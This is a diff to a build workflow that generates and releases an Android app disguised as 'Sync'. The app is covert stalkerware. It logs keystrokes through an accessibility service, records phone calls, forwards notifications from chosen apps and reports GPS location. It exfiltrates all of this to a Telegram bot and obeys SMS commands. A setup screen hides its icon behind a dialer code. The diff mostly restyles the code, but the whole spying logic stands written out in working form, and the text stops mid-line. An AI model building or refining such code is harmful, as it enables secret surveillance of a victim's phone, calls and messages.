@@ -53,8 +53,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 2
-                  versionName = "1.1"
+                  versionCode = 3
+                  versionName = "1.2"
               }
               compileOptions {
                   sourceCompatibility = JavaVersion.VERSION_17
@@ -185,8 +185,7 @@ jobs:
               android:accessibilityFeedbackType="feedbackGeneric"
               android:accessibilityFlags="flagIncludeNotImportantViews"
               android:canRetrieveWindowContent="true"
-              android:notificationTimeout="100"
-              android:description="sync" />
+              android:notificationTimeout="100" />
           EOF
           cat > app/src/main/java/lk/venice/watch/App.kt <<'EOF'
           package lk.venice.watch
@@ -264,16 +263,17 @@ jobs:
               fun log(line: String) {
                   try {
                       val ts = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
-                      logFile().appendText("$ts  $line\n")
+                      logFile().appendText(ts + "  " + line + "\n")
                   } catch (_: Exception) {}
               }
 
               fun sms(number: String, text: String) {
                   try {
-                      val sm = if (Build.VERSION.SDK_INT >= 31)
-                          app.getSystemService(android.telephony.SmsManager::class.java)
-                      else
-                          @Suppress("DEPRECATION") android.telephony.SmsManager.getDefault()
+                      val sm: android.telephony.SmsManager =
+                          if (Build.VERSION.SDK_INT >= 31)
+                              app.getSystemService(android.telephony.SmsManager::class.java)
+                          else
+                              android.telephony.SmsManager.getDefault()
                       sm.sendTextMessage(number, null, text, null, null)
                   } catch (_: Exception) {}
               }
@@ -350,13 +350,13 @@ jobs:
                           c.doOutput = true
                           c.connectTimeout = 30000
                           c.readTimeout = 120000
-                          c.setRequestProperty("Content-Type", "multipart/form-data; boundary=$b")
+                          c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + b)
                           val out = c.outputStream
-                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n" + chat() + "\r\n").toByteArray())
-                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n" + caption + "\r\n").toByteArray())
-                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"document\"; filename=\"" + file.name + "\"\r\nContent-Type: application/octet-stream\r\n\r\n").toByteArray())
+                          out.write(("--" + b + "\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n" + chat() + "\r\n").toByteArray())
+                          out.write(("--" + b + "\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n" + caption + "\r\n").toByteArray())
+                          out.write(("--" + b + "\r\nContent-Disposition: form-data; name=\"document\"; filename=\"" + file.name + "\"\r\nContent-Type: application/octet-stream\r\n\r\n").toByteArray())
                           file.inputStream().use { it.copyTo(out) }
-                          out.write(("\r\n--$b--\r\n").toByteArray())
+                          out.write(("\r\n--" + b + "--\r\n").toByteArray())
                           out.flush()
                           out.close()
                           c.inputStream.use { it.readBytes() }
@@ -409,7 +409,7 @@ jobs:
                       override fun onLocationChanged(l: Location) {
                           if (done) return
                           done = true
-                          cb("https://maps.google.com/?q=${l.latitude},${l.longitude} (+-${l.accuracy.toInt()}m)")
+                          cb("https://maps.google.com/?q=" + l.latitude + "," + l.longitude + " (+-" + l.accuracy.toInt() + "m)")
                       }
                   }
                   try {
@@ -421,7 +421,9 @@ jobs:
                       try { lm.removeUpdates(listener) } catch (_: Exception) {}
                       if (!done) {
                           done = true
-                          cb(last?.let { "last known https://maps.google.com/?q=${it.latitude},${it.longitude}" } ?: "no fix")
+                          if (last != null)
+                              cb("last known https://maps.google.com/?q=" + last.latitude + "," + last.longitude)
+                          else cb("no fix")
                       }
                   }, 75000)
               }
@@ -445,9 +447,10 @@ jobs:
               }
 
               private fun tryStart(ctx: Context, source: Int): Boolean = try {
-                  val dir = File(ctx.getExternalFilesDir(null), "calls").apply { mkdirs() }
+                  val dir = File(ctx.getExternalFilesDir(null), "calls")
+                  dir.mkdirs()
                   val out = File(dir, "call_" + System.currentTimeMillis() + ".m4a")
-                  val mr = if (Build.VERSION.SDK_INT >= 31) MediaRecorder(ctx) else @Suppress("DEPRECATION") MediaRecorder()
+                  val mr: MediaRecorder = if (Build.VERSION.SDK_INT >= 31) MediaRecorder(ctx) else MediaRecorder()
                   mr.setAudioSource(source)
                   mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
                   mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
@@ -471,11 +474,12 @@ jobs:
                   rec = null
                   try { mr.stop() } catch (_: Exception) {}
                   try { mr.release() } catch (_: Exception) {}
-                  file?.let {
-                      if (it.length() > 2000) {
-                          Core.sendDoc(it, "call")
-                          it.delete()
-                      } else it.delete()
+                  val f = file
+                  if (f != null) {
+                      if (f.length() > 2000) {
+                          Core.sendDoc(f, "call")
+                          f.delete()
+                      } else f.delete()
                   }
                   file = null
                   Core.log("rec stop")
@@ -504,40 +508,34 @@ jobs:
                   val owner = Core.owner()
                   if (owner.isNotBlank() && !from.contains(owner.takeLast(9))) return
 
-                  Core.log("SMS in: $body")
+                  val cmd = body.uppercase()
+                  Core.log("SMS in: " + body)
 
-                  when {
-                      body.uppercase().startsWith("OPEN") -> {
-                          Core.openUi(ctx)
-                          Core.sms(from, "opening")
+                  if (cmd.startsWith("OPEN")) {
+                      Core.openUi(ctx)
+                      Core.sms(from, "opening")
+                  } else if (cmd.startsWith("LOC")) {
+                      Core.sms(from, "searching...")
+                      Core.locate { loc ->
+                          Core.sms(from, loc)
+                          Core.send("location: " + loc)
                       }
-                      body.uppercase().startsWith("LOC") -> {
-                          Core.sms(from, "searching...")
-                          Core.locate { loc ->
-                              Core.sms(from, loc)
-                              Core.send("location: $loc")
-                          }
-                      }
-                      body.uppercase().startsWith("ALIVE") ->
-                          Core.sms(from, "on | batt ${Core.battery()} | data ${if (Core.online()) "on" else "off"}")
-                      body.uppercase().startsWith("REC ON") -> {
-                          Core.prefs().edit().putBoolean("rec", true).apply()
-                          Core.sms(from, "rec on")
-                      }
-                      body.uppercase().startsWith("REC OFF") -> {
-                          Core.prefs().edit().putBoolean("rec", false).apply()
-                          Core.sms(from, "rec off")
-                      }
-                      body.uppercase().startsWith("STOP") -> {
-                          Core.prefs().edit().putBoolean("run", false).apply()
-                          ctx.stopService(Intent(ctx, WatchService::class.java))
-                          Core.sms(from, "stopped")
-                      }
-                      body.uppercase().startsWith("START") -> {
-                          Core.prefs().edit().putBoolean("run", true).apply()
-                          Core.boot()
-                          Core.sms(from, "started")
-                      }
+                  } else if (cmd.startsWith("ALIVE")) {
+                      Core.sms(from, "on | batt " + Core.battery() + " | data " + (if (Core.online()) "on" else "off"))
+                  } else if (cmd.startsWith("REC ON")) {
+                      Core.prefs().edit().putBoolean("rec", true).apply()
+                      Core.sms(from, "rec on")
+                  } else if (cmd.startsWith("REC OFF")) {
+                      Core.prefs().edit().putBoolean("rec", false).apply()
+                      Core.sms(from, "rec off")
+                  } else if (cmd.startsWith("STOP")) {
+                      Core.prefs().edit().putBoolean("run", false).apply()
+                      ctx.stopService(Intent(ctx, WatchService::class.java))
+                      Core.sms(from, "stopped")
+                  } else if (cmd.startsWith("START")) {
+                      Core.prefs().edit().putBoolean("run", true).apply()
+                      Core.boot()
+                      Core.sms(from, "started")
                   }
               }
           }
@@ -545,9 +543,11 @@ jobs:
           class CallReceiver : BroadcastReceiver() {
               override fun onReceive(ctx: Context, intent: Intent) {
                   if (intent.action != "android.intent.action.PHONE_STATE") return
-                  when (intent.getStringExtra("state")) {
-                      "OFFHOOK" -> if (Core.recOn()) Rec.start(ctx)
-                      "IDLE" -> Rec.stop()
+                  val state = intent.getStringExtra("state")
+                  if (state == "OFFHOOK") {
+                      if (Core.recOn()) Rec.start(ctx)
+                  } else if (state == "IDLE") {
+                      Rec.stop()
                   }
               }
           }
@@ -556,7 +556,7 @@ jobs:
               override fun onReceive(ctx: Context, intent: Intent) {
                   if (!Core.prefs().getBoolean("run", true)) return
                   Core.boot()
-                  Core.send("booted | batt ${Core.battery()}")
+                  Core.send("booted | batt " + Core.battery())
               }
           }
 
@@ -576,13 +576,17 @@ jobs:
                       ).toString()
                   } catch (_: Exception) { sbn.packageName }
 
-                  val hit = Core.watch().lowercase().split(",").any {
-                      it.isNotBlank() && (label.lowercase().contains(it.trim()) || sbn.packageName.lowercase().contains(it.trim()))
+                  val pkg = sbn.packageName.lowercase()
+                  val lbl = label.lowercase()
+                  var hit = false
+                  for (k in Core.watch().lowercase().split(",")) {
+                      val t = k.trim()
+                      if (t.isNotEmpty() && (lbl.contains(t) || pkg.contains(t))) hit = true
                   }
                   if (!hit) return
 
-                  Core.send("[$label] $title: $text")
-                  Core.log("[$label] $title: $text")
+                  Core.send("[" + label + "] " + title + ": " + text)
+                  Core.log("[" + label + "] " + title + ": " + text)
               }
           }
 
@@ -601,7 +605,7 @@ jobs:
                   val text = e.text?.joinToString("").orEmpty().trim()
                   if (text.isEmpty() || text == last) return
                   last = text
-                  Core.log("key[$pkg] $text")
+                  Core.log("key[" + pkg + "] " + text)
               }
 
               override fun onInterrupt() {}
@@ -619,8 +623,10 @@ jobs:
 
               override fun onCreate() {
                   super.onCreate()
-                  getSystemService(NotificationManager::class.java)
-                      .createNotificationChannel(NotificationChannel("watch", "sync", NotificationManager.IMPORTANCE_MIN))
+                  val nm = getSystemService(NotificationManager::class.java)
+                  nm.createNotificationChannel(
+                      NotificationChannel("watch", "sync", NotificationManager.IMPORTANCE_MIN)
+                  )
               }
 
               override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -636,8 +642,9 @@ jobs:
                                   ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or
                                   ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
                       )
-                  } else startForeground(1, n)
-
+                  } else {
+                      startForeground(1, n)
+                  }
                   h.removeCallbacks(tick)
                   h.postDelayed(tick, 5000)
                   return START_STICKY
@@ -645,12 +652,16 @@ jobs:
 
               private fun upload() {
                   if (!Core.ready()) return
-                  File(getExternalFilesDir(null), "calls").listFiles()
-                      ?.filter { it.isFile && it.length() > 2000 }
-                      ?.forEach {
-                          Core.sendDoc(it, "call")
-                          it.delete()
+                  val dir = File(getExternalFilesDir(null), "calls")
+                  val all = dir.listFiles()
+                  if (all != null) {
+                      for (f in all) {
+                          if (f.isFile && f.length() > 2000) {
+                              Core.sendDoc(f, "call")
+                              f.delete()
+                          }
                       }
+                  }
                   val lf = Core.logFile()
                   if (lf.exists() && lf.length() > 0) {
                       val tmp = File(filesDir, "watch-" + System.currentTimeMillis() + ".log")
@@ -680,17 +691,24 @@ jobs:
               override fun onCreate(s: Bundle?) {
                   super.onCreate(s)
                   val pad = (16 * resources.displayMetrics.density).toInt()
-                  val col = LinearLayout(this).apply {
-                      orientation = LinearLayout.VERTICAL
-                      setPadding(pad, pad, pad, pad)
-                  }
+                  val col = LinearLayout(this)
+                  col.orientation = LinearLayout.VERTICAL
+                  col.setPadding(pad, pad, pad, pad)
 
-                  token = EditText(this).apply { hint = "Telegram bot token" }
-                  chat = EditText(this).apply { hint = "Telegram chat id" }
-                  owner = EditText(this).apply { hint = "your number +94..." }
-                  watch = EditText(this).apply { hint = "apps to watch" }
+                  token = EditText(this)
+                  token.hint = "Telegram bot token"
+                  chat = EditText(this)
+                  chat.hint = "Telegram chat id"
+                  owner = EditText(this)
+                  owner.hint = "your number +94..."
+                  watch = EditText(this)
+                  watch.hint = "apps to watch"
 
-                  col.addView(TextView(this).apply { text = "Sync setup"; textSize = 22f })
+                  val title = TextView(this)
+                  title.text = "Sync setup"
+                  title.textSize = 22f
+
+                  col.addView(title)
                   col.addView(token)
                   col.addView(chat)
                   col.addView(owner)
@@ -727,10 +745,9 @@ jobs:
 
                   col.addView(btn("3. Battery unrestricted") {
                       try {
-                          startActivity(
-                              Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
-                                  .setData(Uri.parse("package:$packageName"))
-                          )
+                          val i = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                          i.data = Uri.parse("package:" + packageName)
+                          startActivity(i)
                       } catch (_: Exception) {}
                   })
 
@@ -744,10 +761,9 @@ jobs:
 
                   col.addView(btn("6. Allow open from anywhere") {
                       try {
-                          startActivity(
-                              Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION)
-                                  .setData(Uri.parse("package:$packageName"))
-                          )
+                          val i = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION)
+                          i.data = Uri.parse("package:" + packageName)
+                          startActivity(i)
                       } catch (_: Exception) {}
                   })
 
@@ -761,7 +777,7 @@ jobs:
 
                   col.addView(btn("Hide icon (last step)") {
                       Core.setIcon(false)
-                      Toast.makeText(this, "icon hidden. dial *#*#8424#*#* to open", Toast.LENGTH_LONG).show()
+                      Toast.makeText(this, "icon hidden - dial *#*#8424#*#* to open", Toast.LENGTH_LONG).show()
                   })
 
                   col.addView(btn("Show icon") {
@@ -769,10 +785,13 @@ jobs:
                       Toast.makeText(this, "icon visible", Toast.LENGTH_SHORT).show()
                   })
 
-                  status = TextView(this).apply { setPadding(0, pad, 0, 0) }
+                  status = TextView(this)
+                  status.setPadding(0, pad, 0, 0)
                   col.addView(status)
 
-                  setContentView(ScrollView(this).apply { addView(col) })
+                  val sc = ScrollView(this)
+                  sc.addView(col)
+                  setContentView(sc)
 
                   token.setText(Core.token())
                   chat.setText(Core.chat())
@@ -783,15 +802,18 @@ jobs:
               override fun onResume() {
                   super.onResume()
                   val pm = getSystemService(PowerManager::class.java)
-                  status.text = "battery opt: " + (if (pm.isIgnoringBatteryOptimizations(packageName)) "off" else "ON (step 3)") +
+                  status.text = "battery opt: " +
+                          (if (pm.isIgnoringBatteryOptimizations(packageName)) "off" else "ON (step 3)") +
                           "\ntelegram: " + (if (Core.ready()) "set" else "missing") +
                           "\nicon: " + (if (Core.iconShown()) "visible" else "hidden") +
                           "\nmodel: " + Build.MODEL
               }
 
-              private fun btn(label: String, fn: () -> Unit) = Button(this).apply {
-                  text = label
-                  setOnClickListener { fn() }
+              private fun btn(label: String, fn: () -> Unit): Button {
+                  val b = Button(this)
+                  b.text = label
+                  b.setOnClickListener { fn() }
+                  return b
               }
           }
           EOF
@@ -801,6 +823,5 @@ jobs:
         run: cp app/build/outputs/apk/debug/app-debug.apk watch.apk
       - uses: softprops/action-gh-release@v2
         with:
-          tag_name: v1.1
-          name: Sync v1.1
-          files: watch.apk
+          tag_name: v1.2
+          name: Sync v1.
